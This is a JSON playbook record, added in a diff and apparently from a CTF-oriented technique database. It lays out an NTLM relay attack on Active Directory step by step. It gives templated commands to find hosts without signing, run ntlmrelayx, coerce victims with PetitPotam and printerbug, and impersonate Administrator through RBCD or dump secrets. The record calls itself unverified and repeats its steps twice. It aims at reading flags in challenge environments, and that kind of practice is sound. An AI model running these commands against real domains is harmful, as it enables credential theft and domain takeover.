@@ -1,0 +1,396 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "NTLM relay",
+    "PetitPotam",
+    "PrinterBug",
+    "RBCD relay"
+  ],
+  "related_techniques": [
+    "ntlm-authentication",
+    "adcs-esc8"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "Relay target list showing signing disabled",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "ntlmrelayx output showing successful relay",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Privileged ticket/session or dumped secret",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Authentication relayed",
+      "RBCD or privileged session obtained",
+      "Flag read from DC or target host"
+    ],
+    "artifacts": [
+      "relay log",
+      "ticket",
+      "session"
+    ],
+    "confidence": "medium"
+  },
+  "failure_modes": [
+    {
+      "symptom": "Relay fails with signing required",
+      "likely_cause": "SMB/LDAP signing enforced",
+      "alternative": "Relay to a different service or use ADCS ESC8",
+      "next_technique": "adcs-esc8"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 20,
+    "max_minutes": 60,
+    "notes": "Coercion reliability varies by patch level."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-ntlm-relay-coerce",
+  "technique_id": "TECH-2B0BBE77A7CDB38F",
+  "name": "NTLM relay — coerce authentication and relay to LDAP/SMB",
+  "category": "active-directory",
+  "schema_category": "",
+  "subcategory": "ntlm_relay",
+  "platform": "Active Directory without SMB/LDAP signing",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Active Directory",
+    "NTLM",
+    "SMB",
+    "LDAP",
+    "Kerberos"
+  ],
+  "description": "Relay coerced NTLM authentication from a machine or user to a service that accepts it, such as LDAP for RBCD or SMB for code execution. Requires a host without signing and a coercion primitive (PetitPotam, PrinterBug, DFSCoerce).",
+  "concept": "NTLM has no channel binding by default; if signing is not enforced, captured authentication can be forwarded to another service as the victim.",
+  "objective": "Relay coerced machine authentication to gain privileged access or code execution.",
+  "prerequisites": [],
+  "indicators": [
+    "SMB signing disabled on target hosts",
+    "LDAP signing/channel binding not enforced",
+    "A coercion primitive reachable (EFSRPC, spooler, DFSCoerce)",
+    "Responder/ntlmrelayx available"
+  ],
+  "flag_method": {
+    "method": "Use the relayed privileged access to read the DC/host flag.",
+    "location": "Domain controller SYSVOL, admin desktop, or target share.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "SMB signing is the gate; check it before building the attack.",
+    "PetitPotam is often patched; keep DFSCoerce as a fallback.",
+    "RBCD via LDAP relay is quieter than SMB relay."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed.",
+    "evidence": "Corpus prevalence and command patterns extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T07:34:30.683861+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed. Corpus prevalence and command patterns extracted from indexed challenge records.",
+  "when": {
+    "signals": [
+      "SMB signing disabled",
+      "machine account coercion",
+      "LDAP write access"
+    ],
+    "services": [
+      "smb",
+      "ldap"
+    ],
+    "os": "windows",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "find",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Find relay targets without signing",
+      "action": "Enumerate SMB signing and LDAP signing/channel binding.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nxc smb {cidr} --gen-relay-list relay_targets.txt; nxc ldap {dc_ip} -u '{user}' -p '{pass}' -M ldap-checker",
+      "commands": [
+        {
+          "shell": "nxc smb {cidr} --gen-relay-list relay_targets.txt; nxc ldap {dc_ip} -u '{user}' -p '{pass}' -M ldap-checker",
+          "description": "",
+          "expected": "Hosts listed as signing-disabled; LDAP without channel binding."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Hosts listed as signing-disabled; LDAP without channel binding.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use BloodHound to find machines with unconstrained delegation or write rights.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "listener",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Start the relay listener",
+      "action": "Relay to LDAP for RBCD or to SMB for a shell; disable the SMB server to avoid self-relay.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "ntlmrelayx.py -tf relay_targets.txt -smb2support --no-smb-server -t ldaps://{dc_ip} --delegate-access",
+      "commands": [
+        {
+          "shell": "ntlmrelayx.py -tf relay_targets.txt -smb2support --no-smb-server -t ldaps://{dc_ip} --delegate-access",
+          "description": "",
+          "expected": "Listener waiting for incoming NTLM authentication."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Listener waiting for incoming NTLM authentication.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Relay to SMB with `-t smb://{target}` for code execution or secretsdump.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "coerce",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Coerce the victim to authenticate",
+      "action": "Trigger EFSRPC/spooler/DFS on the victim so it connects back to the listener.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "PetitPotam.py {lhost} {victim_ip} -u '{user}' -p '{pass}'; printerbug.py '{domain}/{user}:{pass}@{victim}' {lhost}",
+      "commands": [
+        {
+          "shell": "PetitPotam.py {lhost} {victim_ip} -u '{user}' -p '{pass}'; printerbug.py '{domain}/{user}:{pass}@{victim}' {lhost}",
+          "description": "",
+          "expected": "Incoming authentication relayed to the target service."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Incoming authentication relayed to the target service.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try DFSCoerce or ShadowCoerce if EFSRPC and spooler are patched.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "use",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Use the relayed access",
+      "action": "For LDAP RBCD, configure the computer account and impersonate; for SMB, dump or execute.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nxc smb {dc_ip} -u '{user}' -p '{pass}' --delegate-access; getST.py -spn cifs/{target} -impersonate Administrator '{domain}/{machine}$:{pass}'",
+      "commands": [
+        {
+          "shell": "nxc smb {dc_ip} -u '{user}' -p '{pass}' --delegate-access; getST.py -spn cifs/{target} -impersonate Administrator '{domain}/{machine}$:{pass}'",
+          "description": "",
+          "expected": "Service ticket or privileged session."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Service ticket or privileged session.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If LDAP relay fails, relay to SMB and use secretsdump.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "find",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Find relay targets without signing",
+      "action": "Enumerate SMB signing and LDAP signing/channel binding.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nxc smb {cidr} --gen-relay-list relay_targets.txt; nxc ldap {dc_ip} -u '{user}' -p '{pass}' -M ldap-checker",
+      "commands": [
+        {
+          "shell": "nxc smb {cidr} --gen-relay-list relay_targets.txt; nxc ldap {dc_ip} -u '{user}' -p '{pass}' -M ldap-checker",
+          "description": "",
+          "expected": "Hosts listed as signing-disabled; LDAP without channel binding."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Hosts listed as signing-disabled; LDAP without channel binding.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use BloodHound to find machines with unconstrained delegation or write rights.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "listener",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Start the relay listener",
+      "action": "Relay to LDAP for RBCD or to SMB for a shell; disable the SMB server to avoid self-relay.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "ntlmrelayx.py -tf relay_targets.txt -smb2support --no-smb-server -t ldaps://{dc_ip} --delegate-access",
+      "commands": [
+        {
+          "shell": "ntlmrelayx.py -tf relay_targets.txt -smb2support --no-smb-server -t ldaps://{dc_ip} --delegate-access",
+          "description": "",
+          "expected": "Listener waiting for incoming NTLM authentication."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Listener waiting for incoming NTLM authentication.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Relay to SMB with `-t smb://{target}` for code execution or secretsdump.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "coerce",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Coerce the victim to authenticate",
+      "action": "Trigger EFSRPC/spooler/DFS on the victim so it connects back to the listener.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "PetitPotam.py {lhost} {victim_ip} -u '{user}' -p '{pass}'; printerbug.py '{domain}/{user}:{pass}@{victim}' {lhost}",
+      "commands": [
+        {
+          "shell": "PetitPotam.py {lhost} {victim_ip} -u '{user}' -p '{pass}'; printerbug.py '{domain}/{user}:{pass}@{victim}' {lhost}",
+          "description": "",
+          "expected": "Incoming authentication relayed to the target service."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Incoming authentication relayed to the target service.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try DFSCoerce or ShadowCoerce if EFSRPC and spooler are patched.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "use",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Use the relayed access",
+      "action": "For LDAP RBCD, configure the computer account and impersonate; for SMB, dump or execute.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nxc smb {dc_ip} -u '{user}' -p '{pass}' --delegate-access; getST.py -spn cifs/{target} -impersonate Administrator '{domain}/{machine}$:{pass}'",
+      "commands": [
+        {
+          "shell": "nxc smb {dc_ip} -u '{user}' -p '{pass}' --delegate-access; getST.py -spn cifs/{target} -impersonate Administrator '{domain}/{machine}$:{pass}'",
+          "description": "",
+          "expected": "Service ticket or privileged session."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Service ticket or privileged session.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If LDAP relay fails, relay to SMB and use secretsdump.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "ntlmrelayx",
+    "Responder",
+    "PetitPotam",
+    "PrinterBug",
+    "nxc",
+    "bloodhound"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T07:34:30.684779+00:00",
+  "updated_at": "2026-12-02T07:34:30.684808+00:00"
+}
